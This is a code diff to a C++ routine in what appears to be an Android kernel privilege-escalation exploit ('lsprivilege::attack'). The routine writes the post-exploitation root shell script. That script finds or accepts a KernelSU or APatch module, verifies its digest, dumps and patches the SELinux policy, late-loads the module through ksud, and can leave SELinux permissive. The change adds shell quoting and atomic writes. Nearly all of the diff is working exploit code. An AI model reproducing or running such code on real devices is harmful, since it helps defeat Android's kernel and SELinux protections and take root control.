@@ -7,9 +7,12 @@
  */
 
 #include "attack/ops.hpp"
+#include "support/atomic_file.hpp"
 #include "support/fatal_error.hpp"
+#include "support/shell_quote.hpp"
 
 #include "session/exploit_session.hpp"
+#include "session/root_script_policy.hpp"
 
 #include <algorithm>
 #include <array>
@@ -223,55 +226,61 @@ namespace lsprivilege::attack {
         }
     }
 
-    void write_root_script(void) {
+    bool write_root_script(void) {
         std::string script(12288, '\0');
-        support::UniqueFd sfd(
-            open((config::runtime_config_snapshot().root_script_path.c_str()), O_WRONLY | O_CREAT | O_TRUNC, 0755));
-        if (!sfd.valid()) {
-            pr_warning("open root script failed path=%s errno=%d\n",
-                       (config::runtime_config_snapshot().root_script_path.c_str()), errno);
-            return;
-        }
-
+        const config::RuntimeConfig &runtime = config::runtime_config_snapshot();
+        const std::string target = runtime.root_script_path;
+        const std::string home_dir = support::shell_single_quote(runtime.home_dir);
+        const std::string log_path = support::shell_single_quote(runtime.ksu_log_path);
+        const std::string ksud_path = support::shell_single_quote(runtime.ksud_path);
+        const std::string debug_dir = support::shell_single_quote(runtime.debug_dir);
+        const std::string manager_resolution =
+                session::root_manager_resolution_script(!runtime.ksud_path.empty());
+        const std::string stale_module_cleanup =
+                session::root_script_cleanup_stale_modules_script();
+        const std::string module_digest_check =
+                session::root_script_module_digest_check_script();
         int32_t n = snprintf(
             script.data(), script.size(),
             "#!/system/bin/sh\n"
-            "HOME_DIR='%s'\n"
-            "LOG='%s'\n"
+            "HOME_DIR=%s\n"
+            "LOG=%s\n"
             "SAFE_MODE=%d\n"
-            "KSUD='%s'\n"
+            "KSUD=%s\n"
+            "%s"
+            "MODULE_PATH=\"$1\"\n"
+            "MODULE_SHA256=\"$2\"\n"
+            "MODULE_SIZE=\"$3\"\n"
+            "KSU_MODULE=\n"
+            "KSU_MODULE_TMP=\n"
+            "cleanup_module() {\n"
+            "  [ -n \"$KSU_MODULE_TMP\" ] && rm -f \"$KSU_MODULE_TMP\" 2>/dev/null\n"
+            "}\n"
+            "trap 'cleanup_module' EXIT\n"
+            "%s"
             "echo \"[*] root script start uid=$(id -u) euid=$(id -u)\" >\"$LOG\"\n"
             "chmod 644 \"$LOG\" 2>/dev/null\n"
             "echo \"[*] seccomp=$(grep Seccomp /proc/self/status 2>/dev/null | tr '\\n' ' ')\" >>\"$LOG\"\n"
-            "for p in \\\n"
-            "  '*/me.weishu.kernelsu.pr*/lib/arm64/libksud.so' \\\n"
-            "  '*/me.weishu.kernelsu-*/lib/arm64/libksud.so' \\\n"
-            "  '*/com.sukisu.ultra*/lib/arm64/libksud.so' \\\n"
-            "  '*/com.sukisu.nova.pr-*/lib/arm64/libksud.so' \\\n"
-            "  '*/com.sukisu.nova-*/lib/arm64/libksud.so' \\\n"
-            "  '*/com.resukisu.resukisu*/lib/arm64/libksud.so' \\\n"
-            "  '*/org.bakasu.bakasu-*/lib/arm64/libksud.so' \\\n"
-            "  '*/com.kowx712.supermanager*/lib/arm64/libksud.so' \\\n"
-            "  '*/me.bmax.apatch*/lib/arm64/libapd.so'; do\n"
-            "  [ -x \"$KSUD\" ] && break\n"
-            "  KSUD=$(find /data/app -path \"$p\" 2>/dev/null | head -1)\n"
-            "done\n"
-            "if [ ! -x \"$KSUD\" ]; then\n"
-            "  KSUD=$(find /data/app -path '*/com.sukisu.nova-*/lib/arm64/lib*.so' -exec grep -l 'userspace/ksud/src' {} \\; 2>/dev/null | head -1)\n"
+            "if [ -n \"$MODULE_PATH\" ]; then\n"
+            "  if [ ! -f \"$MODULE_PATH\" ]; then\n"
+            "    echo \"[!] victim module missing: $MODULE_PATH\" >>\"$LOG\"\n"
+            "    exit 1\n"
+            "  fi\n"
+            "%s"
+            "  KSU_MODULE=\"$MODULE_PATH\"\n"
+            "  KSU_MODULE_TMP=\"$MODULE_PATH\"\n"
+            "  echo \"[*] module source=victim path=$KSU_MODULE\" >>\"$LOG\"\n"
+            "elif [ \"$MOD_NAME\" = \"kernelsu\" ] && [ -n \"$KSUD\" ]; then\n"
+            "  case \"$KSUD\" in\n"
+            "    */*) KSU_MODULE=\"${KSUD%%/*}/libksud_module.so\" ;;\n"
+            "  esac\n"
+            "  [ -f \"$KSU_MODULE\" ] || KSU_MODULE=\n"
             "fi\n"
-            "if [ ! -x \"$KSUD\" ]; then\n"
-            "  KSUD=$(find /data/app -path '*/com.sukisu.nova.pr-*/lib/arm64/lib*.so' -exec grep -l 'userspace/ksud/src' {} \\; 2>/dev/null | head -1)\n"
-            "fi\n"
-            "for p in /data/local/tmp/ksud /data/adb/ksu/bin/ksud /data/adb/apd; do\n"
-            "  [ -x \"$KSUD\" ] && break\n"
-            "  [ -x \"$p\" ] && KSUD=\"$p\"\n"
-            "done\n"
-            "case \"$KSUD\" in\n"
-            "  *libapd.so|*/apd) MOD_NAME=kernelpatch; MGR_NAME=APatch; DAEMON_NAME=apd ;;\n"
-            "  *) MOD_NAME=kernelsu; MGR_NAME=KernelSU; DAEMON_NAME=ksud ;;\n"
-            "esac\n"
-            "echo \"[*] ${DAEMON_NAME}=$KSUD mod=$MOD_NAME\" >>\"$LOG\"\n"
+            "echo \"[*] manager source=$MANAGER_SOURCE ${DAEMON_NAME}=$KSUD mod=$MOD_NAME\" >>\"$LOG\"\n"
             "echo \"[*] ${DAEMON_NAME}_file=$(ls -l \"$KSUD\" 2>/dev/null)\" >>\"$LOG\"\n"
+            "if [ -n \"$KSU_MODULE\" ]; then\n"
+            "  echo \"[*] module=$KSU_MODULE file=$(ls -l \"$KSU_MODULE\" 2>/dev/null)\" >>\"$LOG\"\n"
+            "fi\n"
             "echo \"[*] uname=$(uname -r)\" >>\"$LOG\"\n"
             "if [ \"$(id -u)\" -ne 0 ]; then\n"
             "  echo '[!] temp su unavailable; aborting' >>\"$LOG\"\n"
@@ -289,7 +298,7 @@ namespace lsprivilege::attack {
             "fi\n"
             /* debug archive: copy kernel/pstore/iomem evidence into the
              * --dump-kernel-log directory (empty disables the dump). */
-            "DEBUG_DIR=\"%s\"\n"
+            "DEBUG_DIR=%s\n"
             "dump_debug() {\n"
             "  [ -n \"$DEBUG_DIR\" ] || return 0\n"
             "  mkdir -p \"$DEBUG_DIR/pstore\" 2>/dev/null || { echo \"[!] debug dump: cannot write $DEBUG_DIR\" >>\"$LOG\"; return 0; }\n"
@@ -321,7 +330,7 @@ namespace lsprivilege::attack {
             "if grep -q \"^${MOD_NAME}[[:space:]]\" /proc/modules 2>/dev/null; then\n"
             "  echo \"[+] $MGR_NAME already loaded\" >>\"$LOG\"\n"
             "fi\n"
-            "if [ \"$MOD_NAME\" != \"kernelpatch\" ]; then\n"
+            "if [ \"$MOD_NAME\" != \"kernelpatch\" ] && [ -z \"$KSU_MODULE\" ]; then\n"
             "  KVER=$(uname -r | cut -d. -f1-2)\n"
             "  AVER=$(uname -r | grep -o 'android[0-9]*' | head -1)\n"
             "  if [ -z \"$AVER\" ] || [ -z \"$KVER\" ]; then\n"
@@ -348,7 +357,7 @@ namespace lsprivilege::attack {
             "  echo '[!] cannot create policy dump' >>\"$LOG\"\n"
             "  exit 1\n"
             "}\n"
-            "trap 'rm -f \"$POLICY\"; dump_debug' EXIT\n"
+            "trap 'rm -f \"$POLICY\"; cleanup_module; dump_debug' EXIT\n"
             "prepare_policy() {\n"
             "  cat /sys/fs/selinux/policy >\"$POLICY\" || return 1\n"
             "  HEADER=$(od -An -tx1 -N24 \"$POLICY\" | tr -d ' \\n')\n"
@@ -401,9 +410,14 @@ namespace lsprivilege::attack {
             "    echo \"[!] $DAEMON_NAME missing; cannot late-load\" >>\"$LOG\"\n"
             "    exit 1\n"
             "  fi\n"
-            "  echo \"[*] late-load ${KMI_ARG:-auto}\" >>\"$LOG\"\n"
             "  chmod 755 \"$KSUD\" 2>/dev/null\n"
-            "  \"$KSUD\" late-load $KMI_ARG >>\"$LOG\" 2>&1\n"
+            "  if [ -n \"$KSU_MODULE\" ]; then\n"
+            "    echo \"[*] late-load --module $KSU_MODULE\" >>\"$LOG\"\n"
+            "    \"$KSUD\" late-load --module \"$KSU_MODULE\" >>\"$LOG\" 2>&1\n"
+            "  else\n"
+            "    echo \"[*] late-load ${KMI_ARG:-auto}\" >>\"$LOG\"\n"
+            "    \"$KSUD\" late-load $KMI_ARG >>\"$LOG\" 2>&1\n"
+            "  fi\n"
             "  echo \"[*] late-load exit=$?\" >>\"$LOG\"\n"
             "fi\n"
             "echo \"[*] temp su uid=$(id -u); watching ${MOD_NAME}.ko\" >>\"$LOG\"\n"
@@ -424,22 +438,25 @@ namespace lsprivilege::attack {
             "else\n"
             "  echo '[!] fixup failed; SELinux left permissive' >>\"$LOG\"\n"
             "fi\n",
-            (config::runtime_config_snapshot().home_dir.c_str()),
-            (config::runtime_config_snapshot().ksu_log_path.c_str()),
+            home_dir.c_str(),
+            log_path.c_str(),
             session::g_exploit_session.profile.safe_mode() ? 1 : 0,
-            (config::runtime_config_snapshot().ksud_path.c_str()),
-            (config::runtime_config_snapshot().debug_dir.c_str()));
+            ksud_path.c_str(),
+            manager_resolution.c_str(),
+            stale_module_cleanup.c_str(),
+            module_digest_check.c_str(),
+            debug_dir.c_str());
         if (n < 0 || n >= static_cast<int32_t>(script.size())) {
             pr_warning("root script too long\n");
-            return;
+            return false;
         }
-        if (write(sfd.get(), script.data(), static_cast<size_t>(n)) != n) {
-            pr_warning("write root script failed errno=%d\n", errno);
+        if (!support::write_file_atomic(
+                target, std::string_view(script.data(), static_cast<size_t>(n)), 0755)) {
+            pr_warning("write root script failed path=%s errno=%d\n", target.c_str(), errno);
+            return false;
         }
-        sfd.reset();
-        chmod((config::runtime_config_snapshot().root_script_path.c_str()), 0755);
-        pr_info("root script written path=%s bytes=%d\n", (config::runtime_config_snapshot().root_script_path.c_str()),
-                n);
+        pr_info("root script written path=%s bytes=%d\n", target.c_str(), n);
+        return true;
     }
 
     /* Find a task through perf sample records. */
